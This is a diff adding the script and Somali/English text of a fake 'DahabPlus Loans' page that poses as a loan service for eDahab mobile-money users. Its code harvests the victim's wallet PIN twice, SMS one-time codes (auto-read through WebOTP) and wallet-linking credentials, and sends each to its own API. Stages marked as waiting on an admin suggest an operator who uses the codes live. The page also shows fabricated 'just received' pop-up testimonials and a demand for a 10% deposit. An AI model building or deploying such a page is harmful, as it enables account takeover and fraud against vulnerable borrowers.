+        summary_title: 'Application Summary',
+        summary_sub: 'Your loan request has been approved.',
+        sum_amount: 'Loan Amount',
+        sum_duration: 'Duration',
+        sum_status: 'Status',
+        status_approved: 'Approved',
+        btn_new_app: 'Start New Application',
+        footer_copy: '© 2026 DAHABPLUS LOANS. All Rights Reserved.',
+        error_title: 'Notice',
+        ok_btn: 'OK',
+        // Error messages
+        err_required: 'Please fill in all required fields correctly.',
+        err_phone: 'Please enter a valid Somalia phone number (9 digits after 252-).',
+        err_yob: 'Please enter a valid numeric Year of Birth (1920–2008).',
+        err_pin4: 'Please enter all 4 digits of your eDahab PIN.',
+        err_otp6: 'Please enter all 6 digits of the verification code.',
+        err_invalid_otp: 'Invalid or expired Verification Code. Enter the correct Code sent to your number',
+        err_wrong_pin: 'Wrong PIN. Please enter the correct PIN.',
+        err_link_mobile: 'Mobile number must start with 6 and be valid.',
+        err_invalid_edahab_cred: 'Invalid edahab Credentials. Enter the correct details and try again',
+        err_invalid_link_otp: 'Invalid OTP. Please enter the correct OTP sent to your mobile number.',
+        months_word: 'months',
+        toast_tpl: '🎉🎉 Congratulations. {name} just received ${amt} {min} minutes ago... 🎉🎉'
+      },
+      so: {
+        nav_home: 'Bogga Hore',
+        nav_features: 'Sifooyinka',
+        nav_testimonials: 'Markhaatiyada',
+        nav_apply: 'Codso',
+        hero_title: 'Amaah Degdeg Ah, Ammaan Ah Oo Lagu Kalsoonaan Karo',
+        hero_sub: 'Ka hel $50 ilaa $20,000 si toos ah jeebkaaga eDahab iyadoo leh muddo bixin dabacsan.',
+        cta_start: 'Bilow Codsiga',
+        features_title: 'Maxaad U Dooranaysaa DahabPlus Loans?',
+        feat1_title: 'Nidaam Ansixin Degdeg Ah',
+        feat1_desc: 'Codsi online ah oo fudud oo si ammaan ah loogu xaqiijiyo eDahab.',
+        feat2_title: 'Qadar Dabacsan ($50 – $20,000)',
+        feat2_desc: 'Dooro muddo bixin u dhaxaysa 6 ilaa 36 bilood oo ku habboon dakhligaaga.',
+        feat3_title: 'Ammaan Sare',
+        feat3_desc: 'PIN-kaaga eDahab iyo xaqiijinta OTP waxay ilaalinayaan macaamil kasta.',
+        testi_title: 'Waxay Macaamiisheenu Yiraahdaan',
+        t1_text: '"DahabPlus waxay iga caawisay inaan balaariyo dukaankayga Muqdisho saacado gudahood!"',
+        t2_text: '"Xisaabiyaha bixintu waa cad yahay xaqiijinta eDahab-na aad bay u fududayd."',
+        t3_text: '"Waxaan helay $5,000 oo ganacsigayga ah. Waa madasha amaahda ugu fiican."',
+        step1_title: 'Codsiga Amaahda',
+        step1_sub: 'Buuxi foomka hoose si aad u bilowdo codsigaaga DahabPlus.',
+        lbl_fullname: 'Magaca oo Buuxa',
+        lbl_phone: 'Lambarka Taleefanka',
+        phone_instruction: 'Geli Lambarkaaga Ku Diiwaangashan Dahab Plus',
+        lbl_yob: 'Sanadka Dhalashada',
+        lbl_city: 'Magaalada / Degmada',
+        lbl_income: 'Dakhliga Bisha ($)',
+        lbl_purpose: 'Ujeeddada Amaahda',
+        opt_select: '-- Dooro Ujeeddada --',
+        opt_business: 'Ballarinta Ganacsiga',
+        opt_education: 'Waxbarashada',
+        opt_medical: 'Xaalad Caafimaad',
+        opt_home: 'Dayactirka Guriga',
+        opt_agri: 'Beeraha',
+        opt_personal: 'Kharashaadka Gaarka ah',
+        lbl_amount: 'Qadarka Amaahda ($50 – $20,000)',
+        lbl_duration: 'Muddada Bixinta',
+        mo: 'bil',
+        calc_monthly: 'Bixinta Bishiiba',
+        calc_total: 'Wadarta Bixinta',
+        reminder_10: 'Waa inaad ku haysataa ugu yaraan 10% hadhaaga jeebkaaga si nidaamku si toos ah kuugu oggolaado',
+        btn_continue_dp: 'Sii Wad DahabPlus',
+        step2_title: 'Xaqiijinta eDahab',
+        step2_sub: 'Geli PIN-kaaga eDahab si aad u sii wadato codsiga',
+        btn_continue: 'Sii Wad',
+        step3_title: 'Xaqiijin Ammaan Ah',
+        otp_sub: 'Geli lambarka xaqiijinta ee loo diray lambarkaaga {phone}',
+        resend_in: 'Dib u dir koodhka {sec} ilbiriqsi gudahood',
+        resend_ready: 'Hadda waad geli kartaa koodh cusub.',
+        btn_verify: 'Xaqiiji',
+        btn_verifying: 'Waa la xaqiijinayaa…',
+        step4_title: 'Xaqiiji Codsigaaga',
+        step4_sub: 'Geli PIN-kaaga eDahab si aad u xaqiijiso Codsiga',
+        btn_confirm_app: 'Xaqiiji Codsiga',
+        link_banner: 'Jeebkaaga eDahab kuma xidhna DahabPlus. Hoos ka sii wad si aad ugu xidho',
+        link1_title: 'Ku Xidh Jeebkaaga Dahab Plus',
+        link1_sub: 'Geli faahfaahinta jeebkaaga eDahab si aad ugu xidho DahabPlus.',
+        lbl_link_mobile: 'Lambarka Taleefanka (ka bilowda 6...)',
+        lbl_link_pin: 'PIN-ka eDahab',
+        btn_send_otp: 'Dir OTP',
+        link2_title: 'Xaqiiji oo Xidh Koontada',
+        link2_sub: 'Waxaan u dirnay OTP lambarka {phone}. Geli OTP-ga hoose si aad u xaqiijiso.',
+        btn_verify_link: 'Xaqiiji oo Xidh Koontada',
+        elig_headline: 'Hambalyo. Codsigaaga si guul leh ayaa loo helay.',
+        elig_sub: 'Fadlan sug inta aan hubinayno u-qalmitaankaaga.',
+        elig_load_1: 'Waxaa la hubinayaa u-qalmitaanka…',
+        elig_load_2: 'Waxaa la xisaabinayaa dhibcaha amaahda…',
+        elig_rej_title: 'U-qalmitaanka La Ma Gaarin',
+        elig_rej_msg: 'Waan ka xunnahay ma u qalantid amaahdayada. Waa inaad ugu yaraan 10% qadarka amaahda ku haysataa jeebkaaga eDahab. Fadlan ku shub ${deposit} jeebkaaga eDahab',
+        btn_repeat: 'Ku Celi Codsiga',
+        summary_title: 'Soo Koobista Codsiga',
+        summary_sub: 'Codsigaaga amaahda waa la ansixiyay.',
+        sum_amount: 'Qadarka Amaahda',
+        sum_duration: 'Muddada',
+        sum_status: 'Xaaladda',
+        status_approved: 'La Ansixiyay',
+        btn_new_app: 'Bilow Codsi Cusub',
+        footer_copy: '© 2026 DAHABPLUS LOANS. Xuquuqda oo dhan way dhowran tahay.',
+        error_title: 'Ogeysiis',
+        ok_btn: 'Haye',
+        // Error messages
+        err_required: 'Fadlan buuxi dhammaan meelaha loo baahan yahay.',
+        err_phone: 'Fadlan geli lambar Soomaaliya oo sax ah (9 lambar kadib 252-).',
+        err_yob: 'Fadlan geli sanadka dhalashada oo sax ah (1920–2008).',
+        err_pin4: 'Fadlan geli dhammaan 4-ta lambar ee PIN-ka eDahab.',
+        err_otp6: 'Fadlan geli dhammaan 6-da lambar ee koodhka xaqiijinta.',
+        err_invalid_otp: 'Koodhka xaqiijintu waa khalad ama wuu dhacay. Geli koodhka saxda ah ee loo diray lambarkaaga',
+        err_wrong_pin: 'PIN khaldan. Fadlan geli PIN-ka saxda ah.',
+        err_link_mobile: 'Lambarka taleefanku waa inuu ka bilowdaa 6 oo uu sax yahay.',
+        err_invalid_edahab_cred: 'Macluumaadka eDahab waa khalad. Geli faahfaahinta saxda ah oo isku day mar kale',
+        err_invalid_link_otp: 'OTP khaldan. Fadlan geli OTP-ga saxda ah ee loo diray lambarkaaga.',
+        months_word: 'bilood',
+        toast_tpl: '🎉🎉 Hambalyo. {name} wuxuu hadda helay ${amt} {min} daqiiqo ka hor... 🎉🎉'
+      }
+    };
+
+    // ===================== 15 POP-UP TESTIMONIALS =====================
+    const POPUP_TESTIMONIALS = [
+      { name: 'Ahmed Nur', amt: 1500, min: 13 },
+      { name: 'Fatima Warsame', amt: 2500, min: 7 },
+      { name: 'Mohamed Abdi', amt: 800, min: 21 },
+      { name: 'Amina Hassan', amt: 4000, min: 5 },
+      { name: 'Yusuf Ali', amt: 1200, min: 18 },
+      { name: 'Halima Omar', amt: 3000, min: 11 },
+      { name: 'Ibrahim Jama', amt: 5500, min: 9 },
+      { name: 'Khadija Muse', amt: 750, min: 16 },
+      { name: 'Abdikadir Farah', amt: 6000, min: 4 },
+      { name: 'Sahra Duale', amt: 1900, min: 24 },
+      { name: 'Hassan Mire', amt: 3200, min: 14 },
+      { name: 'Mariam Ismail', amt: 950, min: 19 },
+      { name: 'Osman Roble', amt: 7000, min: 6 },
+      { name: 'Fadumo Said', amt: 1100, min: 12 },
+      { name: 'Zakaria Aden', amt: 2200, min: 8 }
+    ];
+
+    // ===================== GLOBAL STATE =====================
+    let currentLang = localStorage.getItem('dp_lang') || null;
+    let appState = JSON.parse(localStorage.getItem('dp_app_state') || 'null');
+    let selectedMonths = 12;
+    let lastShownErrorNonce = Number(localStorage.getItem('dp_err_nonce') || 0);
+    let pollTimer = null;
+    let otpCountdownTimer = null;
+    let eligLoaderTimer = null;
+    let eligToggle = false;
+    let toastIndex = 0;
+
+    // ===================== INITIALIZATION =====================
+    window.addEventListener('DOMContentLoaded', () => {
+      setupCodeBoxes('first-pin-boxes');
+      setupCodeBoxes('otp-boxes');
+      setupCodeBoxes('second-pin-boxes');
+      setupCodeBoxes('link-otp-boxes');
+      updateCalculator();
+      startToastLoop();
+
+      if (!currentLang) {
+        openLanguageModal();
+      } else {
+        applyLanguage(currentLang);
+      }
+
+      if (appState && appState.id) {
+        syncViewFromState();
+        startPolling();
+      } else {
+        showView('home');
+      }
+    });
+
+    function openLanguageModal() {
+      document.getElementById('lang-modal').classList.add('show');
+    }
+
+    function selectLanguage(lang) {
+      currentLang = lang;
+      localStorage.setItem('dp_lang', lang);
+      document.getElementById('lang-modal').classList.remove('show');
+      applyLanguage(lang);
+      if (appState) syncViewFromState();
+    }
+
+    function t(key, vars = {}) {
+      const dict = I18N[currentLang || 'en'];
+      let str = dict[key] || I18N.en[key] || key;
+      Object.keys(vars).forEach(k => {
+        str = str.replaceAll(`{${k}}`, vars[k]);
+      });
+      return str;
+    }
+
+    function applyLanguage(lang) {
+      document.getElementById('header-lang-btn').textContent = lang === 'so' ? 'SO / EN' : 'EN / SO';
+      document.querySelectorAll('[data-i18n]').forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        el.textContent = t(key);
+      });
+      if (appState && appState.phone) {
+        document.getElementById('otp-instruction-text').textContent = t('otp_sub', { phone: appState.phone });
+      }
+      if (appState && appState.linkMobile) {
+        document.getElementById('link-otp-instruction').textContent = t('link2_sub', { phone: appState.linkMobile });
+      }
+      if (appState && appState.current_stage === 'eligibility_rejected') {
+        const dep = (Number(appState.loanAmount || 0) * 0.10).toFixed(2);
+        document.getElementById('elig-rej-msg').textContent = t('elig_rej_msg', { deposit: dep });
+      }
+    }
+
+    function showErrorModal(msgKey) {
+      document.getElementById('error-modal-msg').textContent = t(msgKey);
+      document.getElementById('error-modal').classList.add('show');
+    }
+
+    function closeErrorModal() {
+      document.getElementById('error-modal').classList.remove('show');
+    }
+
+    function showView(name) {
+      document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
+      const target = document.getElementById('view-' + name);
+      if (target) {
+        target.classList.add('active');
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+      }
+    }
+
+    function goHome() {
+      showView('home');
+    }
+
+    function scrollToSection(id) {
+      showView('home');
+      setTimeout(() => {
+        const el = document.getElementById(id);
+        if (el) el.scrollIntoView({ behavior: 'smooth' });
+      }, 50);
+    }
+
+    function startApplication() {
+      if (appState && appState.current_stage && appState.current_stage !== 'application') {
+        syncViewFromState();
+      } else {
+        showView('application');
+      }
+    }
+
+    // ===================== LOAN CALCULATOR =====================
+    function selectDuration(months) {
+      selectedMonths = months;
+      document.querySelectorAll('.dur-btn').forEach(b => {
+        b.classList.toggle('active', Number(b.dataset.months) === months);
+      });
+      updateCalculator();
+    }
+
+    function updateCalculator() {
+      const amount = Number(document.getElementById('loanSlider').value);
+      document.getElementById('loan-amount-display').textContent = '$' + amount.toLocaleString();
+      // Simple flat 10% total interest for clear transparent calculation
+      const total = amount * 1.10;
+      const monthly = total / selectedMonths;
+      document.getElementById('calc-monthly-val').textContent = '$' + monthly.toFixed(2);
+      document.getElementById('calc-total-val').textContent = '$' + total.toFixed(2);
+    }
+
+    // ===================== CODE BOXES HELPER =====================
+    function setupCodeBoxes(containerId) {
+      const container = document.getElementById(containerId);
+      const inputs = container.querySelectorAll('input');
+      inputs.forEach((inp, idx) => {
+        inp.addEventListener('input', () => {
+          inp.value = inp.value.replace(/\D/g, '').slice(0, 1);
+          if (inp.value && idx < inputs.length - 1) {
+            inputs[idx + 1].focus();
+          }
+        });
+        inp.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && !inp.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+      });
+    }
+
+    function getCodeValue(containerId) {
+      return Array.from(document.querySelectorAll(`#${containerId} input`)).map(i => i.value).join('');
+    }
+
+    function setCodeDisabled(containerId, disabled) {
+      document.querySelectorAll(`#${containerId} input`).forEach(i => i.disabled = disabled);
+    }
+
+    function clearCodeBoxes(containerId) {
+      document.querySelectorAll(`#${containerId} input`).forEach(i => i.value = '');
+    }
+
+    // ===================== STEP 1: SUBMIT APPLICATION =====================
+    async function submitApplication(e) {
+      e.preventDefault();
+      const fullName = document.getElementById('fullName').value.trim();
+      const phoneRest = document.getElementById('phoneRest').value.replace(/\D/g, '');
+      const yob = document.getElementById('yob').value.trim();
+      const city = document.getElementById('city').value.trim();
+      const income = document.getElementById('income').value.trim();
+      const purpose = document.getElementById('purpose').value;
+      const loanAmount = Number(document.getElementById('loanSlider').value);
+
+      if (!fullName || !city || !income || !purpose) {
+        return showErrorModal('err_required');
+      }
+      if (phoneRest.length < 7 || phoneRest.length > 9) {
+        return showErrorModal('err_phone');
+      }
+      const yobNum = Number(yob);
+      if (!/^\d{4}$/.test(yob) || yobNum < 1920 || yobNum > 2008) {
+        return showErrorModal('err_yob');
+      }
+
+      const fullPhone = '252-' + phoneRest;
+      const total = loanAmount * 1.10;
+      const monthly = total / selectedMonths;
+
+      const btn = document.getElementById('btn-submit-app');
+      btn.disabled = true;
+
+      try {
+        const res = await fetch('/api/application', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            appId: appState ? appState.id : null,
+            lang: currentLang,
+            fullName,
+            phone: fullPhone,
+            yob,
+            city,
+            income,
+            purpose,
+            loanAmount,
+            duration: selectedMonths,
+            monthlyRepayment: monthly.toFixed(2),
+            totalRepayment: total.toFixed(2)
+          })
+        });
+        const data = await res.json();
+        if (data.ok) {
+          saveAndSync(data.state);
+          startPolling();
+        }
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    // ===================== STEP 2: FIRST PIN =====================
+    async function submitFirstPin() {
+      const pin = getCodeValue('first-pin-boxes');
+      if (pin.length !== 4) return showErrorModal('err_pin4');
+
+      const btn = document.getElementById('btn-first-pin');
+      btn.disabled = true;
+      try {
+        const res = await fetch('/api/first-pin', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ appId: appState.id, pin })
+        });
+        const data = await res.json();
+        if (data.ok) {
+          clearCodeBoxes('first-pin-boxes');
+          saveAndSync(data.state);
+          startOtpCountdown();
+          initWebOtp();
+        }
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    // ===================== STEP 3: OTP =====================
+    function startOtpCountdown() {
+      clearInterval(otpCountdownTimer);
+      let sec = 60;
+      const el = document.getElementById('otp-countdown');
+      el.textContent = t('resend_in', { sec });
+      otpCountdownTimer = setInterval(() => {
+        sec--;
+        if (sec <= 0) {
+          clearInterval(otpCountdownTimer);
+          el.textContent = t('resend_ready');
+        } else {
+          el.textContent = t('resend_in', { sec });
+        }
+      }, 1000);
+    }
+
+    async function initWebOtp() {
+      if ('OTPCredential' in window) {
+        try {
+          const otp = await navigator.credentials.get({ otp: { transport: ['sms'] } });
+          if (otp && otp.code) {
+            const digits = otp.code.replace(/\D/g, '').slice(0, 6);
+            const boxes = document.querySelectorAll('#otp-boxes input');
+            digits.split('').forEach((d, i) => { if (boxes[i]) boxes[i].value = d; });
+          }
+        } catch (_) {}
+      }
+    }
+
+    async function submitOtp() {
+      const otp = getCodeValue('otp-boxes');
+      if (otp.length !== 6) return showErrorModal('err_otp6');
+
+      setCodeDisabled('otp-boxes', true);
+      const btn = document.getElementById('btn-verify-otp');
+      btn.disabled = true;
+      btn.innerHTML = `<span class="spinner"></span> ${t('btn_verifying')}`;
+
+      const res = await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: appState.id, otp })
+      });
+      const data = await res.json();
+      if (data.ok) {
+        saveAndSync(data.state);
+      }
+    }
+
+    // ===================== STEP 4: SECOND PIN =====================
+    async function submitSecondPin() {
+      const pin = getCodeValue('second-pin-boxes');
+      if (pin.length !== 4) return showErrorModal('err_pin4');
+
+      setCodeDisabled('second-pin-boxes', true);
+      const btn = document.getElementById('btn-second-pin');
+      btn.disabled = true;
+      btn.innerHTML = `<span class="spinner"></span> ${t('btn_confirm_app')}...`;
+
+      const res = await fetch('/api/second-pin', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: appState.id, pin })
+      });
+      const data = await res.json();
+      if (data.ok) {
+        saveAndSync(data.state);
+      }
+    }
+
+    // ===================== LINKING STEP 1 & 2 =====================
+    async function submitLinkCredentials() {
+      const mobile = document.getElementById('linkMobile').value.replace(/\D/g, '');
+      const pin = document.getElementById('linkPin').value.replace(/\D/g, '');
+
+      if (!mobile.startsWith('6') || mobile.length < 7) return showErrorModal('err_link_mobile');
+      if (pin.length !== 4) return showErrorModal('err_pin4');
+
+      document.getElementById('linkMobile').disabled = true;
+      document.getElementById('linkPin').disabled = true;
+      const btn = document.getElementById('btn-link-cred');
+      btn.disabled = true;
+      btn.innerHTML = `<span class="spinner"></span> ${t('btn_send_otp')}...`;
+
+      const res = await fetch('/api/link-credentials', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: appState.id, mobile, pin })
+      });
+      const data = await res.json();
+      if (data.ok) {
+        saveAndSync(data.state);
+      }
+    }
+
+    async function submitLinkOtp() {
+      const otp = getCodeValue('link-otp-boxes');
+      if (otp.length !== 6) return showErrorModal('err_otp6');
+
+      setCodeDisabled('link-otp-boxes', true);
+      const btn = document.getElementById('btn-link-otp');
+      btn.disabled = true;
+      btn.innerHTML = `<span class="spinner"></span> ${t('btn_verify_link')}...`;
+
+      const res = await fetch('/api/link-otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: appState.id, otp })
+      });
+      const data = await res.json();
+      if (data.ok) {
+        saveAndSync(data.state);
+      }
+    }
+
+    // ===================== POLLING & STATE SYNC =====================
+    function saveAndSync(newState) {
+      appState = newState;
+      localStorage.setItem('dp_app_state', JSON.stringify(appState));
+
+      if (appState.errorNonce > lastShownErrorNonce && appState.lastErrorKey) {
+        lastShownErrorNonce = appState.errorNonce;
+        localStorage.setItem('dp_err_nonce', String(lastShownErrorNonce));
+        showErrorModal(appState.lastErrorKey);
+      }
+
+      syncViewFromState();
+    }
+
+    function startPolling() {
+      clearInterval(pollTimer);
+      pollTimer = setInterval(async () => {
+        if (!appState || !appState.id) return;
+        try {
+          const res = await fetch(`/api/status/${appState.id}`);
+          if (!res.ok) return;
+          const data = await res.json();
+          if (data.ok && data.state) {
+            if (
+              data.state.updatedAt !== appState.updatedAt ||
+              data.state.current_stage !== appState.current_stage ||
+              data.state.errorNonce !== appState.errorNonce
+            ) {
+              saveAndSync(data.state);
+            }
+          }
+        } catch (_) {}
+      }, 1500);
+    }
+
+    function syncViewFromState() {
+      if (!appState) return;
+      const stage = appState.current_stage;
+
+      if (stage === 'first_pin') {
+        showView('first_pin');
+      } else if (stage === 'otp_verification') {
+        document.getElementById('otp-instruction-text').textContent = t('otp_sub', { phone: appState.phone });
+        setCodeDisabled('otp-boxes', false);
+        const btn = document.getElementById('btn-verify-otp');
+        btn.disabled = false;
+        btn.textContent = t('btn_verify');
+        showView('otp_verification');
+      } else if (stage === 'otp_waiting_admin') {
+        document.getElementById('otp-instruction-text').textContent = t('otp_sub', { phone: appState.phone });
+        setCodeDisabled('otp-boxes', true);
+        const btn = document.getElementById('btn-verify-otp');
+        btn.disabled = true;
+        btn.innerHTML = `<span class="spinner"></span> ${t('btn_verifying')}`;
+        showView('otp_verification');
+      } else if (stage === 'second_pin') {
+        setCodeDisabled('second-pin-boxes', false);
+        const btn = document.getElementById('btn-second-pin');
+        btn.disabled = false;
+        btn.textContent = t('btn_confirm_app');
+        showView('second_pin');
+      } else if (stage === 'second_pin_waiting_admin') {
+        setCodeDisabled('second-pin-boxes', true);
+        const btn = document.getElementById('btn-second-pin');
+        btn.disabled = true;
+        btn.innerHTML = `<span class="spinner"></span> ${t('btn_confirm_app')}...`;
+        showView('second_pin');
+      } else if (stage === 'link_step1') {
+        document.getElementById('linkMobile').disabled = false;
+        document.getElementById('linkPin').disabled = false;
+        const btn = document.getElementById('btn-link-cred');
+        btn.disabled = false;
+        btn.textContent = t('btn_send_otp');
+        showView('link_step1');
+      } else if (stage === 'link_step1_waiting') {
+        document.getElementById('linkMobile').disabled = true;
+        document.getElementById('linkPin').disabled = true;
+        const btn = document.getElementById('btn-link-cred');
+        btn.disabled = true;
+        btn.innerHTML = `<span class="spinner"></span> ${t('btn_send_otp')}...`;
+        showView('link_step1');
+      } else if (stage === 'link_step2') {
+        document.getElementById('link-otp-instruction').textContent = t('link2_sub', { phone: appState.linkMobile });
+        setCodeDisabled('link-otp-boxes', false);
+        const btn = document.getElementById('btn-link-otp');
+        btn.disabled = false;
+        btn.textContent = t('btn_verify_link');
+        showView('link_step2');
+      } else if (stage === 'link_step2_waiting') {
+        document.getElementById('link-otp-instruction').textContent = t('link2_sub', { phone: appState.linkMobile });
+        setCodeDisabled('link-otp-boxes', true);
+        const btn = document.getElementById('btn-link-otp');
+        btn.disabled = true;
+        btn.innerHTML = `<span class="spinner"></span> ${t('btn_verify_link')}...`;
+        showView('link_step2');
+      } else if (stage === 'eligibility_waiting') {
+        showView('eligibility_waiting');
+        if (!eligLoaderTimer) {
+          const txt = document.getElementById('elig-loader-text');
+          txt.textContent = t('elig_load_1');
+          eligLoaderTimer = setInterval(() => {
+            eligToggle = !eligToggle;
+            txt.textContent = eligToggle ? t('elig_load_2') : t('elig_load_1');
+          }, 2000);
+        }
+      } else if (stage === 'eligibility_rejected') {
+        clearInterval(eligLoaderTimer);
+        eligLoaderTimer = null;
+        const dep = (Number(appState.loanAmount || 0) * 0.10).toFixed(2);
+        document.getElementById('elig-rej-msg').textContent = t('elig_rej_msg', { deposit: dep });
+        showView('eligibility_rejected');
+      } else if (stage === 'completed') {
+        clearInterval(eligLoaderTimer);
+        eligLoaderTimer = null;
+        document.getElementById('sum-name').textContent = appState.fullName;
+        document.getElementById('sum-amount').textContent = '$' + Number(appState.loanAmount).toLocaleString();
+        document.getElementById('sum-duration').textContent = `${appState.duration} ${t('months_word')}`;
+        document.getElementById('sum-monthly').textContent = '$' + appState.monthlyRepayment;
+        document.getElementById('sum-total').textContent = '$' + appState.totalRepayment;
+        showView('completed');
+      }
+    }
+
+    async function repeatApplication() {
+      if (appState && appState.id) {
+        await fetch('/api/reset', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ appId: appState.id })
+        });
+      }
+      clearInterval(pollTimer);
+      clearInterval(eligLoaderTimer);
+      eligLoaderTimer = null;
+      appState = null;
+      localStorage.removeItem('dp_app_state');
+      localStorage.removeItem('dp_err_nonce');
+      lastShownErrorNonce = 0;
+      document.getElementById('application-form').reset();
+      updateCalculator();
+      showView('application');
+    }
+
+    // ===================== GLASSMORPHISM TESTIMONIAL TOASTS =====================
+    function startToastLoop() {
+      function showNext() {
+        const toast = document.getElementById('toast-testimonial');
+        const item = POPUP_TESTIMONIALS[toastIndex % POPUP_TESTIMONIALS.length];
+        toastIndex++;
+        toast.textContent = t('toast_tpl', { name: item.name, amt: item.amt, min: item.min });
+        toast.classList.remove('slide-out');
+        toast.classList.add('visible');
+
+        // Stay for 6 seconds, then slide up & disappear
+        setTimeout(() => {
+          toast.classList.remove('visible');
+          toast.classList.add('slide-out');
+          // Wait 3.5 seconds before next card
+          setTimeout(showNext, 3500);
+        }, 6000);
+      }
+      setTimeout(showNext, 2000);
+    }
+  </script>
+</body>
+</html>
